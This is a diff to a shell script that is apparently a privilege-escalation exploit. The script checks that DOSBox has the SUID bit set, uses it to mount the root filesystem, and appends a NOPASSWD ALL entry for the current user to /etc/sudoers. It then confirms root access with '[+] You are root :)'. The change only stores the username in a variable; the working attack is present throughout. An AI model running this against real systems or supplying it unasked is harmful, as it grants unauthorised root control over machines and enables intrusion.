@@ -7,7 +7,8 @@ else
     echo "[-] Dosbox does not have SUID bit set"
     exit 1
 fi
-$dosbox -c 'mount c /' -c "echo $(whoami) ALL=(ALL:ALL) NOPASSWD: ALL >>c:\\etc\\sudoers" -c exit > /dev/null 2>&1
+user=$(whoami)
+$dosbox -c 'mount c /' -c "echo $user ALL=(ALL:ALL) NOPASSWD: ALL >>c:\\etc\\sudoers" -c exit > /dev/null 2>&1
 echo "[+] Adding user to /etc/sudoers"
 if [ "$(sudo -n whoami)" == "root" ]; then
     echo "[+] You are root :)"
